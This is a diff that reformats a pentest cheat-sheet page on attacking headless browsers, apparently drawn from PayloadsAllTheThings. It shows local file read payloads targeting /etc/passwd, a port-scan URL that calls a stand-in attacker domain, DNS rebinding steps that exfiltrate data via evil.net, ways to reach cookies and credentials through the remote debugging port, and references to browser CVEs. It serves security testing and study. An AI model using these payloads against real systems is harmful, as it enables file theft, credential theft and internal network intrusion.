@@ -1,48 +1,53 @@
 # Headless Browser
 
-Source page: https://hexbrainai.com/payloads/Headless%20Browser
+---
 
-## Overview
+> Kategori: **Client-Side & Browser** · Total Bab: **8** · Sumber: https://hexbrainai.com/payloads/Headless%20Browser
 
-> A headless browser is a web browser without a graphical user interface. It works just like a regular browser, such as Chrome or Firefox, by interpreting HTML, CSS, and JavaScript, but it does so in the background, without displaying any visuals.
-> Headless browsers are primarily used for automated tasks, such as web scraping, testing, and running scripts. They are particularly useful in situations where a full-fledged browser is not needed, or where resources (like memory or CPU) are limited.
+---
 
-Sources:
+## 1. Overview
+
+> A headless browser is a web browser without a graphical user interface. It works just like a regular browser, such as Chrome or Firefox, by interpreting HTML, CSS, and JavaScript, but it does so in the background, without displaying any visuals. Headless browsers are primarily used for automated tasks, such as web scraping, testing, and running scripts. They are particularly useful in situations where a full-fledged browser is not needed, or where resources (like memory or CPU) are limited.
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Headless%20Browser/README.md#headless-browser
 
-## Headless Commands
+---
+
+## 2. Headless Commands
 
 Example of headless browsers commands:
 
-- Google Chrome ps1 Copy google-chrome --headless[=(new|old)] --print-to-pdf https://www.google.com
-- Mozilla Firefox ps1 Copy firefox --screenshot https://www.google.com
-- Microsoft Edge ps1 Copy "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --headless --disable-gpu --window-size=1280,720 --screenshot="C:\tmp\screen.png" "https://google.com"
+- Google Chrome
+  ```shell
+  google-chrome --headless[=(new|old)] --print-to-pdf https://www.google.com
+  ```
+- Mozilla Firefox
+  ```shell
+  firefox --screenshot https://www.google.com
+  ```
+- Microsoft Edge
+  ```shell
+  "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --headless --disable-gpu --window-size=1280,720 --screenshot="C:\tmp\screen.png" "https://google.com"
+  ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Headless%20Browser/README.md#headless-commands
 
-## Local File Read > Insecure Flags
+---
 
-If the target is launched with the
---allow-file-access
-option
+## 3. Local File Read > Insecure Flags
 
-ps1
-Copy
+If the target is launched with the `--allow-file-access` option
 
-```
+```shell
 google-chrome-stable --disable-gpu --headless=new --no-sandbox --no-first-run --disable-web-security -–allow-file-access-from-files --allow-file-access --allow-cross-origin-auth-prompt --user-data-dir
 ```
 
-Since the file access is allowed, an atacker can create and expose an HTML file which captures the content of the
-/etc/passwd
-file.
+Since the file access is allowed, an atacker can create and expose an HTML file which captures the content of the `/etc/passwd` file.
 
-javascript
-8 lines
-Copy
-
-```
+```javascript
 <script>
   async function getFlag(){
     response = await fetch("file:///etc/passwd");
@@ -53,131 +58,148 @@ Copy
 </script>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Headless%20Browser/README.md#insecure-flags
 
-## Local File Read > PDF Rendering
+---
+
+## 4. Local File Read > PDF Rendering
 
 Consider a scenario where a headless browser captures a copy of a webpage and exports it to PDF, while the attacker has control over the URL being processed.
 
-Target:
-google-chrome-stable --headless[=(new|old)] --print-to-pdf https://site/file.html
+Target: `google-chrome-stable --headless[=(new|old)] --print-to-pdf https://site/file.html`
 
-- Javascript Redirect html 7 lines Copy 1 2 3 4 5 6 7 < html > < body > < script > window . location = "/etc/passwd" </ script > </ body > </ html >
-- Iframe html 5 lines Copy 1 2 3 4 5 < html > < body > < iframe src = "/etc/passwd" height = "640" width = "640" > </ iframe > </ body > </ html >
+- Javascript Redirect
+  ```html
+  <html>
+      <body>
+          <script>
+              window.location="/etc/passwd"
+          </script>
+      </body>
+  </html>
+  ```
+- Iframe
+  ```html
+  <html>
+      <body>
+          <iframe src="/etc/passwd" height="640" width="640"></iframe>
+      </body>
+  </html>
+  ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Headless%20Browser/README.md#pdf-rendering
 
-## Remote Debugging Port
+---
 
-The Remote Debugging Port in a headless browser (like Headless Chrome or Chromium) is a TCP port that exposes the browser’s DevTools Protocol so external tools (or scripts) can connect and control the browser remotely. It usually listen on port
-9222
-but it can be changed with
---remote-debugging-port=
-.
+## 5. Remote Debugging Port
 
-Target
-:
-google-chrome-stable --headless=new --remote-debugging-port=XXXX ./index.html
+The Remote Debugging Port in a headless browser (like Headless Chrome or Chromium) is a TCP port that exposes the browser’s DevTools Protocol so external tools (or scripts) can connect and control the browser remotely. It usually listen on port **9222** but it can be changed with `--remote-debugging-port=`.
 
-Tools
-:
+**Target**: `google-chrome-stable --headless=new --remote-debugging-port=XXXX ./index.html`
 
-- slyd0g/WhiteChocolateMacademiaNut - Interact with Chromium-based browsers' debug port to view open tabs, installed extensions, and cookies
-- slyd0g/ripWCMN.py - WCMN alternative using Python to fix the websocket connection with an empty origin Header.
+**Tools**:
 
-> [!NOTE]
-> Since Chrome update from December 20, 2022, you must start the browser with the argument
-> --remote-allow-origins="*"
-> to connect to the websocket with WhiteChocolateMacademiaNut.
+- [slyd0g/WhiteChocolateMacademiaNut](https://github.com/slyd0g/WhiteChocolateMacademiaNut) - Interact with Chromium-based browsers' debug port to view open tabs, installed extensions, and cookies
+- [slyd0g/ripWCMN.py](https://gist.githubusercontent.com/slyd0g/955e7dde432252958e4ecd947b8a7106/raw/d96c939adc66a85fa9464cec4150543eee551356/ripWCMN.py) - WCMN alternative using Python to fix the websocket connection with an empty `origin` Header.
 
-Exploits
-:
+> [!NOTE]  
+>   Since Chrome update from December 20, 2022, you must start the browser with the argument `--remote-allow-origins="*"` to connect to the websocket with WhiteChocolateMacademiaNut.
 
-- Connect and interact with the browser: chrome://inspect/#devices , opera://inspect/#devices
-- Kill the currently running browser and use the --restore-last-session to get access to the user's tabs
-- Data stored in the settings (username, passwords, token): chrome://settings
-- Port Scan: In a loop open http://localhost:<port>/json/new?http://[ATTACKER.DOMAIN.TLD]/?port=<port>
-- Leak UUID: Iframe: http://127.0.0.1:<port>/json/version json 8 lines Copy 1 2 3 4 5 6 7 8 { "Browser" : "Chrome/136.0.7103.113" , "Protocol-Version" : "1.3" , "User-Agent" : "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/136.0.0.0 Safari/537.36" , "V8-Version" : "13.6.233.10" , "WebKit-Version" : "537.36 (@76fa3c1782406c63308c70b54f228fd39c7aaa71)" , "webSocketDebuggerUrl" : "ws://127.0.0.1:9222/devtools/browser/d815e18d-57e6-4274-a307-98649a9e6b87" }
-- Local File Read: pich4ya/chrome_remote_debug_lfi.py
-- Node inspector --inspect works like a --remote-debugging-port ps1 3 lines Copy 1 2 3 node --inspect app.js # default port 9229 node --inspect=4444 app.js # custom port 4444 node --inspect=0.0.0.0:4444 app.js
+**Exploits**:
 
-Starting from Chrome 136, the switches
---remote-debugging-port
-and
---remote-debugging-pipe
-won't be respected if attempting to debug the default Chrome data directory. These switches must now be accompanied by the
---user-data-dir
-switch to point to a non-standard directory.
+- Connect and interact with the browser: `chrome://inspect/#devices`, `opera://inspect/#devices`
+- Kill the currently running browser and use the `--restore-last-session` to get access to the user's tabs
+- Data stored in the settings (username, passwords, token): `chrome://settings`
+- Port Scan: In a loop open `http://localhost:<port>/json/new?http://[ATTACKER.DOMAIN.TLD]/?port=<port>`
+- Leak UUID: Iframe: `http://127.0.0.1:<port>/json/version`
+  ```json
+  {
+      "Browser": "Chrome/136.0.7103.113",
+      "Protocol-Version": "1.3",
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) HeadlessChrome/136.0.0.0 Safari/537.36",
+      "V8-Version": "13.6.233.10",
+      "WebKit-Version": "537.36 (@76fa3c1782406c63308c70b54f228fd39c7aaa71)",
+      "webSocketDebuggerUrl": "ws://127.0.0.1:9222/devtools/browser/d815e18d-57e6-4274-a307-98649a9e6b87"
+  }
+  ```
+- Local File Read: [pich4ya/chrome_remote_debug_lfi.py](https://gist.github.com/pich4ya/5e7d3d172bb4c03360112fd270045e05)
+- Node inspector `--inspect` works like a `--remote-debugging-port`
+  ```shell
+  node --inspect app.js # default port 9229
+  node --inspect=4444 app.js # custom port 4444
+  node --inspect=0.0.0.0:4444 app.js
+  ```
 
-The flag
---user-data-dir=/path/to/data_dir
-is used to specify the user's data directory, where Chromium stores all of its application data such as cookies and history. If you start Chromium without specifying this flag, you’ll notice that none of your bookmarks, favorites, or history will be loaded into the browser.
+Starting from Chrome 136, the switches `--remote-debugging-port` and `--remote-debugging-pipe` won't be respected if attempting to debug the default Chrome data directory. These switches must now be accompanied by the `--user-data-dir` switch to point to a non-standard directory.
 
-Sources:
+The flag `--user-data-dir=/path/to/data_dir` is used to specify the user's data directory, where Chromium stores all of its application data such as cookies and history. If you start Chromium without specifying this flag, you’ll notice that none of your bookmarks, favorites, or history will be loaded into the browser.
+
+**Referensi:**
 - https://github.com/slyd0g/WhiteChocolateMacademiaNut
 - https://gist.githubusercontent.com/slyd0g/955e7dde432252958e4ecd947b8a7106/raw/d96c939adc66a85fa9464cec4150543eee551356/ripWCMN.py
 - https://gist.github.com/pich4ya/5e7d3d172bb4c03360112fd270045e05
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Headless%20Browser/README.md#remote-debugging-port
 
-## Network > Port Scanning
+---
+
+## 6. Network > Port Scanning
 
 Port Scanning: Timing attack
 
-- Dynamically insert an <img> tag pointing to a hypothetical closed port. Measure time to onerror.
+- Dynamically insert an `<img>` tag pointing to a hypothetical closed port. Measure time to onerror.
 - Repeat at least 10 times → average time to get an error for a closed port
 - Test random port 10 times and measure time to error
-- If time_to_error(random_port) > time_to_error(closed_port)*1.3 → port is opened
+- If `time_to_error(random_port) > time_to_error(closed_port)*1.3` → port is opened
 
-Consideration
-:
+**Consideration**:
 
 - Chrome blocks by default a list of "known ports"
 - Chrome blocks access to local network addresses except localhost through 0.0.0.0
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Headless%20Browser/README.md#port-scanning
 
-## Network > DNS Rebinding
+---
 
-- nccgroup/singularity - A DNS rebinding attack framework.
+## 7. Network > DNS Rebinding
 
-1. Chrome will make 2 DNS requests: A and AAAA records AAAA response with valid Internet IP A response with internal IP
+- [nccgroup/singularity](https://github.com/nccgroup/singularity) - A DNS rebinding attack framework.
+
+1. Chrome will make 2 DNS requests: `A` and `AAAA` records
+   - `AAAA` response with valid Internet IP
+   - `A` response with internal IP
 2. Chrome will connect in priority to the IPv6 (evil.net)
 3. Close IPv6 listener just after first response
 4. Open Iframe to evil.net
 5. Chrome will attempt to connect to the IPv6 but as it will fail it will fallback to the IPv4
 6. From top window, inject script into iframe to exfiltrate content
 
-Sources:
+**Referensi:**
 - https://github.com/nccgroup/singularity
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Headless%20Browser/README.md#dns-rebinding
 
-## CVE
+---
+
+## 8. CVE
 
 Exploiting a headless browser using a known vulnerability (CVE) involves several steps, from vulnerability research to payload execution. Below is a structured breakdown of the process:
 
 Identify the headless browser with the User-Agent, then choose an exploit targeting the browser's component: V8 engine, Blink renderer, Webkit, etc.
 
-- Chrome CVE: 2024-9122 - WASM type confusion due to imported tag signature subtyping , CVE-2025-5419 - Out of bounds read and write in V8
-- Firefox : CVE-2024-9680 - Use after free
+- Chrome CVE: [2024-9122 - WASM type confusion due to imported tag signature subtyping](https://issues.chromium.org/issues/365802567), [CVE-2025-5419 - Out of bounds read and write in V8](https://nvd.nist.gov/vuln/detail/CVE-2025-5419)
+- Firefox : [CVE-2024-9680 - Use after free](https://nvd.nist.gov/vuln/detail/CVE-2024-9680)
 
-The
---no-sandbox
-option disables the sandbox feature of the renderer process.
+The `--no-sandbox` option disables the sandbox feature of the renderer process.
 
-javascript
-3 lines
-Copy
-
-```
+```javascript
 const browser = await puppeteer.launch({
     args: ['--no-sandbox']
 });
 ```
 
-Sources:
+**Referensi:**
 - https://issues.chromium.org/issues/365802567
 - https://nvd.nist.gov/vuln/detail/CVE-2025-5419
 - https://nvd.nist.gov/vuln/detail/CVE-2024-9680
